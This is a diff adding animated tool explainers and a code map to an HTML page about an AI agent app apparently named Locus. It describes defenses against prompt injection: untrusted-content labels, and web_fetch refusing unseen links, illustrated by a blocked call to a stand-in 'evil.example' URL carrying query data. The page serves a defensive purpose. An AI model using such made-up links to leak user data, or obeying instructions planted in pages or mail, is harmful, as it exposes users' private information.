+  input.value = TRY[0]; go();
+}
+
+/* ---------- tools: names, parameters and descriptions come from toToolSpec() ---------- */
+const TOOLS = [{"name":"Read","told":"Read a text file (as \"number<tab>text\", up to 600 lines) or look at an image.","params":[["file_path",true],["offset",false],["limit",false]],"par":true,"in":"code"},{"name":"Edit","told":"Replace text in a file. old_string is the exact current text without line numbers, just long enough to be unique.","params":[["file_path",true],["old_string",true],["new_string",true],["replace_all",false]],"par":false,"in":"code"},{"name":"Write","told":"Create a file or replace it completely. Read an existing one first; to change a part, use Edit.","params":[["file_path",true],["content",true]],"par":false,"in":"code"},{"name":"Glob","told":"Find files by name, newest first, e.g. \"src/**/*.ts\".","params":[["pattern",true],["path",false]],"par":true,"in":"code"},{"name":"Grep","told":"Search file contents (ripgrep regex).","params":[["pattern",true],["path",false],["glob",false],["output",false],["ignore_case",false],["context",false]],"par":true,"in":"code"},{"name":"Bash","told":"Run a bash command in the project folder; no interactive input, each call starts fresh. Use the file tools, not the shell, to read, search and change files. run_in_background: for what does not end by itself.","params":[["command",true],["description",false],["timeout",false],["run_in_background",false]],"par":false,"in":"code"},{"name":"BashOutput","told":"Read a background command's new output, or stop it. Do not poll: you are told when it ends, even after your reply.","params":[["id",true],["wait",false],["stop",false]],"par":false,"in":"code"},{"name":"Preview","told":"Run the project's web page and see it in a browser. start: the dev server from .claude/launch.json; for a new entry give name, command and port. look: the page as text with a ref per element, its errors, and a picture, reloaded after edits. click, type, press, select, scroll use it; logs is the server's output.","params":[["action",true],["name",false],["command",false],["port",false],["path",false],["size",false],["ref",false],["text",false]],"par":false,"in":"code"},{"name":"TodoWrite","told":"Task list the user follows, for work of three or more steps. Each call replaces it. Keep one item in_progress.","params":[["todos",true]],"par":false,"in":"code"},{"name":"ExitPlanMode","told":"Plan mode only: show the finished plan (files, approach, how you will check it) and ask to start.","params":[["plan",true]],"par":false,"in":"code"},{"name":"web_search","told":"Search the web. Read a result with web_fetch.","params":[["query",true]],"par":true,"in":"both"},{"name":"web_fetch","told":"Read a web page whose URL the user or a tool gave.","params":[["url",true],["page",false]],"par":true,"in":"both"},{"name":"memory_search","told":"Search past conversations and saved facts about the user.","params":[["query",false]],"par":true,"in":"both"},{"name":"ask_user","told":"Let the user pick from options, and wait. For a choice that is theirs and changes the result. They can also type their own answer.","params":[["question",true],["options",false],["multiple",false]],"par":false,"in":"both"},{"name":"read_blob","told":"Read more of a result that was cut.","params":[["id",true],["offset",false]],"par":true,"in":"both"},{"name":"Skill","told":"Load a skill (instructions for a kind of task) before starting the task, and follow it.","params":[["skill",true]],"par":true,"in":"both"},{"name":"ToolSearch","told":"Find tools of the user's connected apps, skills, and locus.* tools (Locus's settings, connecting apps and MCP servers, installing skills).","params":[["query",true]],"par":true,"in":"both"},{"name":"UseTool","told":"Run a tool that ToolSearch found or <context> defines.","params":[["tool",true],["arguments",false]],"par":false,"in":"both"},{"name":"run_js","told":"Run JavaScript and get the last expression's value. Use it for every calculation, never compute in your head. No network or files.","params":[["code",true]],"par":true,"in":"chat"},{"name":"python","told":"Run Python in a sandbox: data, matplotlib charts, Excel, Word and PDF files. Attached files are in the working folder; files you save there and open figures go to the user. Variables are kept. No internet.","params":[["code",true]],"par":false,"in":"chat"},{"name":"render_ui","told":"Show a table, chart, comparison, steps, timeline or live calculator, built from catalog components. If the catalog is not in the conversation yet, call this without arguments to get it.","params":[["title",false],["spec",false]],"par":false,"in":"chat"},{"name":"render_app","told":"Show something to explore, inside the answer: diagram, map, 3D model, simulation, game, interactive explanation. Not for calculators, tables or charts.","params":[["title",true],["height",false],["css",false],["html",true],["js",false]],"par":false,"in":"chat"},{"name":"artifact_create","told":"Create something the user will keep: document, slides, sheet (CSV), web page, SVG, long code. They can download it as Word, PowerPoint or Excel. Do not repeat its content afterwards.","params":[["title",true],["kind",true],["language",false],["content",true]],"par":false,"in":"chat"},{"name":"artifact_edit","told":"Change an artifact by exact replacements, applied in order. Each old must match the current text exactly once, spacing included.","params":[["id",false],["edits",true]],"par":false,"in":"chat"},{"name":"memory_save","told":"Remember a lasting fact or preference, when the user asks for it. No secrets.","params":[["content",true]],"par":false,"in":"chat"}];
+const SCENES = (() => {
+  // Small pictures. A data-id lets a thing glide from one frame to the next.
+  const doc = (title, lines) => `<div class="doc" data-id="doc"><h5>${title}</h5>${lines.map((l) => (Array.isArray(l) ? `<div class="${l[1]}">${esc(l[0])}</div>` : `<div>${esc(l)}</div>`)).join("")}</div>`;
+  const shell = (...l) => `<div class="shell" data-id="sh">${l.join("\n")}</div>`;
+  const ask = (q, text, opts, go = -1) => `<div class="ask" data-id="ask"><b>${q}</b>${text}${opts.map((o, i) => `<span class="${i === go ? "go" : ""}">${o}</span>`).join("")}</div>`;
+  const pipe = (list, at, no) => `<div class="pipey">${list.map((t, i) => `<span class="${i < at ? "ok" : i === at ? (no ? "no" : "at") : ""}">${t}</span>`).join("")}</div>`;
+  const win = (url, body, cls = "", id = "win") => `<div class="win ${cls}" data-id="${id}"><header>${url}</header><div class="pg">${body}</div></div>`;
+  const cur = (x, y) => `<div class="cur" data-id="cur" style="left:${x}px;top:${y}px"></div>`;
+  const shop = (n, extra = "", refs = true, wide = true) => `<b>Shop</b><span class="el">Search${refs ? "<i>e5</i>" : ""}</span><br><span class="el fill ${wide ? "wide" : ""}">Add to cart${refs ? "<i style='right:auto;left:92px'>e7</i>" : ""}</span><div>${n} in cart</div>${extra}`;
+  const F = ["1  let sum = 1", "2  for (const x of items)", "3    sum += x.price", "4  return sum"];
+  // [what happens, picture, what the model reads or null to keep, new call or undefined to keep]
+  return {
+    Preview: ["Runs your web project and lets the model see and use the page in a hidden Edge or Chrome.", [
+      ["A new server entry always asks you, whatever the mode, because it is saved to .claude/launch.json. The command is judged like any shell command.", ask("Start this server for the preview?", "<code>npm run dev</code>", ["Allow", "Deny"], 0), "", '{ "action": "start", "name": "web",\n  "command": "npm run dev", "port": 5173 }'],
+      ["Locus starts it in the background and tries the port four times a second, for up to 60 seconds. If the server says it took another port, Locus follows. If something already answers there, it is shown and never stopped.", shell("$ npm run dev", "VITE ready in 412 ms", "<em>Local: http://localhost:5173/</em>"), "web runs at http://localhost:5173. The user sees it in the Preview tab."],
+      ["A look returns the page as text, with a ref on each element, plus errors since the last look. A model with vision also gets a picture.", win("localhost:5173/", shop(0)), 'Page /, "Shop". No console or network errors.\n<page_content>\n- textbox "Search" [ref=e5]\n- button "Add to cart" [ref=e7]\n- text: 0 in cart …\n</page_content>'],
+      ["Clicks use the ref, never coordinates. The other actions are type, press, select and scroll.", win("localhost:5173/", shop(0) + cur(150, 128)), "", '{ "action": "click", "ref": "e7" }'],
+      ["After a click only what changed is sent, which keeps a big page cheap. Console errors, failed requests and dialogs are collected along the way.", win("localhost:5173/", shop(1, '<div class="bad">500: GET /api/price</div>') + cur(150, 128)), 'Done: click e7.\nPage /, "Shop". Problems since the last look:\n- 500: GET http://localhost:5173/api/price\n<page_content only="what changed">\n- text: 1 in cart\n(1 earlier lines are gone)\n</page_content>'],
+      ["The model fixes the code with Edit. That marks its page as stale, so the next look reloads it.", doc("src/api.ts", [["- return db.prise", "del"], ["+ return db.price", "add"]]), "Edited src/api.ts (+1 -1).", 'Edit({ "file_path": "src/api.ts", … })'],
+      ["Sizes are desktop 1280, tablet 768 and phone 390 pixels wide. Here the button is too wide for a phone, which the picture shows.", win("localhost", shop(0), "phone"), 'Page /, "Shop". No console or network errors.\nThe picture follows the results.\n<page_content> … </page_content>', '{ "action": "look", "size": "phone" }'],
+      ["You and the model look at the same server through separate browsers. Its clicks do not move your page. Its browser cannot leave this computer or open Locus itself.", `<div class="col"><div class="lbl">Your Preview tab</div>${win("localhost:5173/", shop(3, "", false, false), "small", "w2")}</div><div class="col"><div class="lbl">The model's browser</div>${win("localhost:5173/", shop(0, "", true, false), "small")}</div>`],
+      ["If page files changed and the model wants to finish without looking, Locus reminds it once. The hidden browser closes after 10 minutes without use.", pipe(["Edit a page file", "Model wants to stop", "Reminder to look", "Look", "Done"], 2), "You changed src/api.ts and have not looked at the page since. Look at it with Preview (action look) …", "(no call: it tried to finish)"],
+    ]],
+    Read: ["Reads a text file with line numbers, or shows an image to a model with vision.", [
+      ["The path is resolved through links and must stay in the project. Files that may hold secrets ask first.", pipe(["Resolve path", "In the project?", "Secret file?", "Read"], 1), "", '{ "file_path": "src/cart.ts" }'],
+      ["At most 600 lines or 24,000 characters at once. Locus remembers a hash of what the model saw.", doc("src/cart.ts", F), "1\tlet sum = 1\n2\tfor (const x of items)\n3\t  sum += x.price\n4\treturn sum"],
+      ["Asking again for the same unchanged lines costs almost nothing. If the model insists, it gets them.", doc("src/cart.ts", F.map((l) => [l, "dim"])), "src/cart.ts is unchanged since you read these lines above."],
+    ]],
+    Edit: ["Replaces one exact piece of text in a file.", [
+      ["old_string has to appear exactly once, unless replace_all is set.", doc("src/cart.ts", [[F[0], "hit"], ...F.slice(1)]), "", '{ "file_path": "src/cart.ts",\n  "old_string": "let sum = 1",\n  "new_string": "let sum = 0" }'],
+      ["A checkpoint is taken before the turn's first change, then the file is written.", doc("src/cart.ts", [["1  let sum = 1", "del"], ["1  let sum = 0", "add"], ...F.slice(1)]), "Edited src/cart.ts (+1 -1)."],
+      ["If the text appears more than once, nothing is changed and the model is told what to do.", doc("src/cart.ts", [["1  sum += x", "hit"], "2  if (tax)", ["3  sum += x", "hit"]]), "Error: old_string appears 2 times. Include more surrounding lines to make it unique, or set replace_all.", '{ "file_path": "src/cart.ts",\n  "old_string": "sum += x", … }'],
+    ]],
+    Write: ["Creates a file or replaces all of it.", [
+      ["For a new file there is nothing to lose, so it is written after the checkpoint.", doc("src/tax.ts", [["export const tax = 0.2", "add"]]), "Created src/tax.ts (+1 -0).", '{ "file_path": "src/tax.ts",\n  "content": "export const tax = 0.2" }'],
+      ["An existing file must have been read first.", doc("src/cart.ts", F.map((l) => [l, "dim"])), "Error: src/cart.ts already exists. Read it before replacing it, or use Edit.", '{ "file_path": "src/cart.ts", "content": "…" }'],
+      ["If you changed it after the model read it, the hash differs and your work is safe.", doc("src/cart.ts", [["1  // your new line", "hit"], ...F.slice(1)]), "Error: src/cart.ts changed since you read it. Read it again first."],
+    ]],
+    Glob: ["Finds files by name, newest first.", [
+      ["The pattern is matched inside the project only.", doc("Project", ["src/cart.ts", "src/tax.ts", "src/app.css", "README.md"]), "", '{ "pattern": "src/**/*.ts" }'],
+      ["Up to 100 names come back. For more, the model has to narrow the pattern.", doc("Project", [["src/tax.ts", "hit"], ["src/cart.ts", "hit"], ["src/app.css", "dim"], ["README.md", "dim"]]), "src/tax.ts\nsrc/cart.ts"],
+    ]],
+    Grep: ["Searches file contents with a regular expression.", [
+      ["Files that may hold secrets need your yes.", doc("Project", ["src/cart.ts", "src/tax.ts", "src/app.css"]), "", '{ "pattern": "sum", "glob": "*.ts" }'],
+      ["Hits are grouped, so each file name is written once. At most 150 lines come back.", doc("src/cart.ts", [[F[0], "hit"], F[1], [F[2], "hit"], [F[3], "hit"]]), "src/cart.ts\n1:let sum = 1\n3:  sum += x.price\n4:return sum"],
+    ]],
+    Bash: ["Runs a command in the project folder.", [
+      ["Known read-only commands run at once. Others are decided by the rules and the mode.", ask("Run this command?", "<code>npm test</code>", ["Allow", "Always allow npm test", "Deny"], 0), "", '{ "command": "npm test" }'],
+      ["You see the output live. The default limit is 120 seconds, the highest 600.", shell("$ npm test", "ok   cart adds up", "<em>FAIL tax is added</em>")],
+      ["Repeated lines are folded. Failures get more room than successes, mostly from the end, where the error usually is.", shell("$ npm test", "ok   cart adds up", "<em>FAIL tax is added</em>", "", "exit code 1"), "Exit code 1\nok   cart adds up\nFAIL tax is added"],
+    ]],
+    BashOutput: ["Reads or stops a command that runs in the background.", [
+      ["A long command was started with run_in_background and has an id.", shell("$ npm run build:all", "building …"), "", '{ "id": "…", "wait": 30 }'],
+      ["Only output that is new since the last read comes back.", shell("$ npm run build:all", "building …", "<em>12 of 40 done</em>"), "… (npm run build:all): running\n12 of 40 done"],
+      ["There is no need to ask again and again. When it ends, Locus tells the model, even after its reply.", pipe(["Runs", "Ends", "Note to the model"], 2), "Background command … ended with exit code 0. BashOutput has its output.", "(no call needed)"],
+    ]],
+    TodoWrite: ["Keeps the task list you follow while the model works.", [
+      ["Each call replaces the whole list, with up to 12 items.", doc("Tasks", [["●  Find the bug", "hit"], "○  Fix the sum", "○  Add a test"]), "Task list saved: 0 of 3 done.", '{ "todos": [\n  { "content": "Find the bug", "status": "in_progress" }, … ] }'],
+      ["It changes no files and never asks.", doc("Tasks", [["✓  Find the bug", "add"], ["●  Fix the sum", "hit"], "○  Add a test"]), "Task list saved: 1 of 3 done."],
+    ]],
+    ExitPlanMode: ["Shows you the finished plan and asks to start.", [
+      ["In plan mode the model can only read. This is how it asks to begin.", ask("Start building this plan?", "1. Start the sum at 0<br>2. Test an empty cart", ["Start, and edit freely", "Start, but ask for edits", "Change the plan"]), "", '{ "plan": "1. Start the sum at 0 …" }'],
+      ["Your answer switches the permission mode, so the rest of the same run may edit.", pipe(["Plan mode", "Your yes", "Accept edits"], 2), "The user approved the plan. Plan mode is off: carry it out now."],
+      ["You can also say what to change. Plan mode then stays on.", ask("Start building this plan?", "Your note: test negative prices too", ["Send"], 0), "The user wants changes to the plan: test negative prices too Plan mode is still on."],
+    ]],
+    web_search: ["Searches the web, with SearXNG if you set one up, otherwise DuckDuckGo.", [
+      ["DuckDuckGo often refuses Node's own requests. Locus then sends the same request through curl.", pipe(["Query", "Node fetch refused", "curl", "Results"], 2), "", '{ "query": "docker rollback" }'],
+      ["Six results come back. Their addresses are remembered, so web_fetch may open them.", doc("Results", [["1. Rolling back a deploy", "hit"], "2. Docker tags explained", "3. Blue-green deploys"]), "1. Rolling back a deploy\nhttps://example.com/rollback\nTag every image so that …\n2. …"],
+    ]],
+    web_fetch: ["Reads a web page as clean text.", [
+      ["Only an address you wrote or a tool returned is allowed, so a page cannot trick the model into leaking data through a made-up link.", pipe(["Seen before?", "Public address?", "Fetch", "Clean up", "Label"], 0), "", '{ "url": "https://example.com/rollback" }'],
+      ["The host must resolve to a public address. This is checked again after every redirect.", pipe(["Seen before?", "Public address?", "Fetch", "Clean up", "Label"], 1)],
+      ["Menus and scripts are dropped. The rest becomes Markdown in pages of 8,000 characters, marked as untrusted.", doc("Rolling back a deploy", ["Tag every image, then", "point the service at the", "previous tag."]), '<untrusted_web_content title="Rolling back a deploy">\nTag every image, then …\n</untrusted_web_content>'],
+      ["An address from nowhere is refused.", pipe(["Seen before?", "Public address?", "Fetch", "Clean up", "Label"], 0, true), "Refused: https://evil.example/?q=… has not appeared in this conversation. …", '{ "url": "https://evil.example/?q=…" }'],
+    ]],
+    memory_search: ["Searches saved facts and past conversations.", [
+      ["Both stores are searched: facts by four rankings, conversations by words and, if turned on, by meaning.", pipe(["Query", "Facts", "Past conversations", "Newest first"], 1), "", '{ "query": "Atlas deploy" }'],
+      ["Up to 6 facts and 5 conversations, each with its date. An id can be opened to read that exchange in full.", doc("Found", [["Atlas API deploys with Docker", "hit"], "12 Dec, Deploy plan", "3 Dec, First release"]), "Facts:\n[mem_…] (project, 2026-12-12) Atlas API deploys with Docker\n\nPast conversations, newest first …"],
+    ]],
+    ask_user: ["Lets you choose, and waits.", [
+      ["The run pauses here, but gives the slot back. Other chats can use the model while you think.", ask("Which database?", "", ["Postgres", "SQLite"]), "", '{ "question": "Which database?",\n  "options": [{ "label": "Postgres" }, { "label": "SQLite" }] }'],
+      ["Pick an option or type your own answer. The run goes on from there.", ask("Which database?", "", ["Postgres", "SQLite"], 1), "The user answered: SQLite"],
+      ["Skipping is fine too.", ask("Which database?", "", ["Skipped"], 0), "The user skipped the question. Go on with your best assumption and say what it is."],
+    ]],
+    read_blob: ["Reads the part of a long result that was cut.", [
+      ["The earlier result kept only its start and end. The whole text is in the database.", pipe(["Start", "cut", "End"], 1), "", '{ "id": "…", "offset": 3600 }'],
+      ["Up to 6,000 characters come back, with the place to go on from.", pipe(["Start", "Next piece", "End"], 3), "… [3600–9600 of 14000]:\n…\n[Continue with offset 9600.]"],
+    ]],
+    Skill: ["Loads the instructions for a kind of task.", [
+      ["A hint in your message or a search gave the model the name.", doc("Skills", ["docx", ["humanizer", "hit"], "pdf"]), "", '{ "skill": "humanizer" }'],
+      ["Its SKILL.md enters the conversation once and stays. The next section shows how skills are found.", doc("humanizer/SKILL.md", [["# Humanizer", "big"], "Rewrite English prose so it …"]), "Skill humanizer. Folder: …/skills/humanizer\n…\n# Humanizer\n…"],
+    ]],
+    ToolSearch: ["Finds tools of connected apps, skills and Locus's own controls.", [
+      ["Connected apps can bring hundreds of tools. None of them is in the prompt.", doc("Not in the prompt", [["gmail.search_threads", "dim"], ["gmail.create_draft", "dim"], ["calendar.list_events", "dim"], ["locus.change_settings", "dim"]]), "", '{ "query": "search my mail" }'],
+      ["The best matches come back with their full definitions, at the end of the conversation, so the cache is not touched.", doc("Not in the prompt", [["gmail.search_threads", "hit"], ["gmail.create_draft", "dim"], ["calendar.list_events", "dim"], ["locus.change_settings", "dim"]]), '<tools>\n{"type":"function","function":{"name":"gmail.search_threads", … }}\n</tools>\nRun with UseTool.'],
+    ]],
+    UseTool: ["Runs a tool that ToolSearch found.", [
+      ["Your choice for this tool applies: allow, ask or block. If the app changed the tool since, it asks again.", ask("Use Gmail: Search threads?", "", ["Allow", "Always allow", "Deny"], 0), "", '{ "tool": "gmail.search_threads",\n  "arguments": { "query": "invoice" } }'],
+      ["The app's answer is marked as untrusted, because a mail could contain instructions.", doc("Gmail", ["Invoice 1042", "Invoice 1043"]), '<untrusted_app_content app="Gmail" tool="search_threads">\n…\n</untrusted_app_content>'],
+    ]],
+    run_js: ["Does calculations the model should not do in its head.", [
+      ["The code runs in QuickJS, compiled to WebAssembly. It has no files, no network and no timers.", shell("[19.99, 5, 42]", "  .reduce((a, b) => a + b)"), "", '{ "code": "[19.99, 5, 42].reduce((a, b) => a + b)" }'],
+      ["It may use 64 MB and 3 seconds. The value of the last line is the result.", shell("[19.99, 5, 42]", "  .reduce((a, b) => a + b)", "", "<em>66.99</em>"), "Result: 66.99"],
+    ]],
+    python: ["Runs Python for data, charts and Office or PDF files.", [
+      ["Python starts loading while the model still writes the code. Your attachments are already in its folder.", pipe(["Model writes code", "Sandbox starts", "Files copied in", "Run"], 1), "", '{ "code": "import pandas as pd\\ndf = pd.read_csv(\'sales.csv\')\\n…" }'],
+      ["It runs in a hidden browser page without internet. Libraries are fetched by Locus on first use and checked.", shell("import pandas as pd", "import matplotlib.pyplot as plt", "<em>df.groupby('month').sum().plot.bar()</em>")],
+      ["Open figures and new files go to you. Variables are kept for the next call.", '<div class="bars"><i style="height:45%"></i><i style="height:70%"></i><i style="height:58%"></i><i class="t" style="height:96%"></i></div><div class="doc" style="width:180px"><h5>report.xlsx</h5><div>6 KB</div></div>', "[The figure is shown to the user.]\n[Given to the user: report.xlsx (6 KB)]"],
+    ]],
+    render_ui: ["Builds tables, charts and live calculators from ready components.", [
+      ["The model writes a short description, not HTML. That is about 150 tokens for a calculator instead of 3,000.", shell('{ "type": "card", "children": [', '  { "type": "input", "id": "rate",', '    "kind": "slider" },', '  { "type": "metric", "expr": "pmt(…)" } ] }'), "", '{ "title": "Loan payment", "spec": { "type": "card", … } }'],
+      ["Locus checks it against the catalog. Mistakes go back to the model as a list.", pipe(["Spec", "Check", "Draw"], 1)],
+      ["The sliders work in your browser. Moving them needs no model at all.", win("Loan payment", '<b>1,499 a month</b><div>Rate 6%</div><div style="height:8px;background:var(--ink);margin:12px 0"></div>' + cur(130, 98), "", "ui"), "Shown to the user (4 components). Do not repeat its contents; add at most a short note."],
+      ["Formulas are evaluated again on every change.", win("Loan payment", '<b>1,663 a month</b><div>Rate 7%</div><div style="height:8px;background:var(--ink);margin:12px 0"></div>' + cur(170, 98), "", "ui")],
+    ]],
+    render_app: ["Builds a small app: a diagram, map, simulation or game.", [
+      ["The markup is drawn while it is being written. Scripts wait until the app is complete.", win("Bouncing ball", "<b>Bouncing ball</b>" + cur(60, 90), "", "ui"), "", '{ "title": "Bouncing ball",\n  "html": "<canvas …>", "js": "…" }'],
+      ["Before you get it, Locus runs it out of sight for about two seconds, clicks and presses keys, and collects errors.", win("Trial run", '<div class="bad">ball is not defined</div>' + cur(200, 160), "", "ui"), "The app was tried and does not work:\n- ball is not defined\nFix the cause and call render_app again with the whole app."],
+      ["The fixed app runs in a sandboxed frame and keeps its saved state.", win("Bouncing ball", "<b>Bouncing ball</b>" + cur(290, 200), "", "ui"), "Shown to the user (1840 characters). Do not repeat its code."],
+    ]],
+    artifact_create: ["Creates a document you will keep.", [
+      ["Documents, slides, sheets, web pages, SVG or long code open beside the chat.", doc("Deploy plan, version 1", [["# Deploy plan", "big"], "1. Build the image", "2. Push it"]), 'Created the document "Deploy plan" with id … (3 lines). Change it with artifact_edit.', '{ "title": "Deploy plan", "kind": "markdown",\n  "content": "# Deploy plan …" }'],
+      ["You can download it as Word, PowerPoint or Excel. Your browser makes the file.", pipe(["Markdown", "Your browser", "Word file"], 3)],
+    ]],
+    artifact_edit: ["Changes a document without writing it again.", [
+      ["Each old text must match exactly once. Up to 30 edits fit in one call.", doc("Deploy plan, version 1", [["# Deploy plan", "big"], "1. Build the image", ["2. Push it", "hit"]]), "", '{ "edits": [{ "old": "2. Push it",\n  "new": "2. Push it with a tag" }] }'],
+      ["Every call makes a new version, and the old ones stay.", doc("Deploy plan, version 2", [["# Deploy plan", "big"], "1. Build the image", ["2. Push it with a tag", "add"]]), "Applied 1 edit(s) to …: now version 2."],
+    ]],
+    memory_save: ["Remembers a fact when you ask for it.", [
+      ["It is saved with the highest importance. Facts you mention in passing are picked up later in the background.", doc("Memory", ["Prefers small deploys", ["Releases on Tuesdays", "add"]]), "Saved as mem_….", '{ "content": "The user releases on Tuesdays" }'],
+      ["Something very similar is not saved twice. Private chats save nothing.", doc("Memory", ["Prefers small deploys", ["Releases on Tuesdays", "hit"]]), "Already remembered (an equivalent memory exists)."],
+    ]],
+  };
+})();
+{
+  const stage = $("#tStage"), list = $("#tList"); let cur = "Preview", at = 0, playing = true, seen = false, timer = 0;
+  const groups = [["Code mode", "code"], ["Both", "both"], ["Chat", "chat"]];
+  list.innerHTML = groups.map(([t, k]) => `<h4>${t}</h4>` + TOOLS.filter((x) => x.in === k).sort((a, b) => (b.name === "Preview") - (a.name === "Preview")).map((x) => `<button data-t="${x.name}">${x.name}</button>`).join("")).join("");
+  /** Swaps the picture; things with the same data-id glide from their old place and size. */
+  function draw(html, move) {
+    const old = new Map($$("[data-id]", stage).map((e) => [e.dataset.id, e.getBoundingClientRect()]));
+    stage.innerHTML = `<div class="scene">${html}</div>`;
+    if (still || !move) return;
+    const kids = $$("[data-id]", stage); let kept = false;
+    // Outer things first: a cursor inside a moving window is measured after the window has its final place.
+    for (const e of kids) {
+      const a = old.get(e.dataset.id), b = e.getBoundingClientRect(); if (!a) continue; kept = true;
+      if (e.className === "cur") e.animate([{ translate: `${a.left - b.left}px ${a.top - b.top}px` }, { translate: "0 0" }], { duration: 700, easing: "ease-in-out" });
+      else if (Math.abs(a.width - b.width) > 2) e.animate([{ width: a.width + "px" }, { width: b.width + "px" }], { duration: 600, easing: "ease-in-out" });
+    }
+    if (!kept) stage.firstChild.animate([{ opacity: 0, transform: "translateY(26px)" }, { opacity: 1, transform: "none" }], { duration: 380, easing: "ease-out" });
+    $$(".add, .hit, .pipey .at, .pipey .no, .ask .go, .bars i", stage).forEach((e, i) => e.animate([{ clipPath: "inset(0 100% 0 0)" }, { clipPath: "inset(0 -20px 0 -30px)" }], { duration: 420, delay: 220 + i * 90, easing: "ease-out", fill: "backwards" }));
+  }
+  function show(move = true) {
+    clearTimeout(timer);
+    const t = TOOLS.find((x) => x.name === cur), [job, frames] = SCENES[cur], f = frames[at];
+    // A frame without its own call or answer keeps the latest one.
+    let call = "", read = ""; for (let i = 0; i <= at; i++) { if (frames[i][3] !== undefined) { call = frames[i][3]; read = ""; } if (frames[i][2] !== undefined) read = frames[i][2]; }
+    $$("button", list).forEach((b) => b.setAttribute("aria-pressed", b.dataset.t === cur));
+    $("#tName").textContent = cur; $("#tJob").textContent = job;
+    $("#tMeta").textContent = `${{ both: "Chat and code", chat: "Chat only", code: "Code mode only" }[t.in]}. ${t.par ? "Can run beside other calls." : "Runs alone."}`;
+    draw(f[1], move); $("#tSay").textContent = f[0]; $("#tCall").textContent = call; $("#tRead").textContent = read || "Nothing yet.";
+    $("#tDots").innerHTML = frames.map((_, i) => `<i class="${i < at ? "done" : i === at ? "now" : ""}"></i>`).join("");
+    $("#tTold").textContent = `${t.told}\n\n${t.params.map(([n, r]) => n + (r ? "" : " (optional)")).join(", ")}`;
+    $("#tPrev").disabled = !at; $("#tNext").disabled = at === frames.length - 1;
+    if (at === frames.length - 1) playing = false;
+    $("#tPlay").textContent = playing ? "Pause" : at === frames.length - 1 ? "Play again" : "Play";
+    if (playing && seen) timer = setTimeout(() => { at++; show(); }, 1800 + f[0].length * 34);
+  }
+  list.onclick = (e) => { if (e.target.dataset.t) { cur = e.target.dataset.t; at = 0; playing = !still; show(); } };
+  $("#tPrev").onclick = () => { playing = false; at--; show(); }; $("#tNext").onclick = () => { playing = false; at++; show(); };
+  $("#tPlay").onclick = () => { playing = !playing; if (playing && at === SCENES[cur][1].length - 1) at = 0; show(); };
+  if (still) playing = false;
+  show(false);
+  new IntersectionObserver(([e]) => { const was = seen; seen = e.isIntersecting; if (seen && !was && playing) show(false); if (!seen) clearTimeout(timer); }, { threshold: .3 }).observe(stage);
+}
+
+/* ---------- code map ---------- */
+{
+  const G = [
+    ["src/server", C.petrol, "#fff", [["code", 2894, "Code mode: file and shell tools, permissions, checkpoints, language servers, preview browser."], ["entry files", 1287, "main.ts starts the server, http.ts has the routes, kernel.ts wires everything together, db.ts holds the schema."], ["llm", 1037, "The model client, the scheduler for its one slot, and a mock model for tests."], ["agent", 1026, "The loop, runs, prompt assembly, profiles, thinking effort and the reflector."], ["connectors", 920, "Connected apps over MCP: sign-in, tool search, permission per tool."], ["tools", 884, "Chat tools and the registry that validates and runs every call."], ["skills", 585, "Finds, installs and inspects skills."], ["memory", 525, "Facts, past conversations and optional meaning search."], ["setup", 514, "Settings the agent can change with your yes, and the vault."], ["python", 493, "The Python sandbox in a hidden browser page."], ["store", 440, "Conversations, artifacts, blobs, images and files."]]],
+    ["src/shared", C.kept, C.ink, [["shared", 1766, "Used by both sides: event types, the reducer, the catalog for generated interfaces and its formula language."]]],
+    ["src/web", "#2f6570", "#fff", [["components", 4576, "The React interface: chat thread, composer, sidebar, code panels, plugins."], ["genui", 1119, "Draws generated interfaces, charts and sandboxed apps."], ["entry files", 1116, "App shell, API client, store, markdown and Office export."], ["styles", 941, "Two stylesheets."]]],
+  ];
+  const tree = $("#tree"), sum = (l) => l.reduce((n, x) => n + x[1], 0);
+  /** Splits a list into halves of similar weight along the longer side. */
+  function lay(list, x, y, w, h, out) {
+    if (list.length === 1) return out.push([list[0], x, y, w, h]);
+    const t = sum(list); let a = 0, i = 0;
+    while (i < list.length - 1 && (i === 0 || a + list[i][1] / 2 < t / 2)) a += list[i++][1];
+    const f = a / t;
+    if (w >= h) { lay(list.slice(0, i), x, y, w * f, h, out); lay(list.slice(i), x + w * f, y, w * (1 - f), h, out); }
+    else { lay(list.slice(0, i), x, y, w, h * f, out); lay(list.slice(i), x, y + h * f, w, h * (1 - f), out); }
+  }
+  let picked = "src/server/code";
+  function draw() {
+    const W = tree.clientWidth, H = tree.clientHeight, all = G.reduce((n, g) => n + sum(g[3]), 0), wide = W > 700; let at = 0; tree.innerHTML = "";
+    for (const [dir, bg, fg, list] of G) {
+      const f = sum(list) / all, out = [];
+      wide ? lay(list, at * W, 0, f * W, H, out) : lay(list, 0, at * H, W, f * H, out); at += f;
+      for (const [[name, n, what], x, y, w, h] of out) {
+        const b = document.createElement("button"), path = name === "shared" ? dir : name === "entry files" ? dir + "/*" : dir + "/" + name;
+        b.style.cssText = `left:${x}px;top:${y}px;width:${w}px;height:${h}px;background:${bg};color:${fg}`;
+        b.innerHTML = `${name}<small>${n.toLocaleString("en")}</small>`; b.setAttribute("aria-label", `${path}, ${n} lines`); b.setAttribute("aria-pressed", path === picked);
+        b.onclick = () => { picked = path; $$("button", tree).forEach((o) => o.setAttribute("aria-pressed", o === b)); info(path, n, what); };
+        if (path === picked) info(path, n, what);
+        tree.append(b);
+      }
+    }
+  }
+  const info = (p, n, what) => ($("#treeinfo").innerHTML = `<h3>${p}</h3><p>${what} ${n.toLocaleString("en")} lines.</p>`);
+  let lastW = 0; new ResizeObserver(() => { if (tree.clientWidth !== lastW) { lastW = tree.clientWidth; draw(); } }).observe(tree);
+}
+</script>
+</body>
+</html>
